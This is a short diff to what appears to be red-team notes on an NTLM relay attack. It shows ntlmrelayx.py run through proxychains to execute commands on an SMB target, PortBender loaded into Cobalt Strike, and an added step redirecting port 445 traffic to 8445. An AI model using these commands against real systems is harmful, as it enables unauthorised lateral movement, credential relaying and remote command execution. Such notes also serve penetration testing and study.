@@ -26,3 +26,7 @@ socks 1080
 proxychains ntlmrelayx.py -t smb://<target> -smb2support --no-http-server --no-wcf-server -c <command>
 ```
 7. Upload PortBender https://github.com/praetorian-inc/PortBender to the C:\Windows\system32\drivers folder and load PortBender.cna within Cobalt Strike > Script Manager 
+8. Use portbender to redirect traffic from TCP/445 to TCP/8445
+
+`PortBender redirect 445 8445`
+
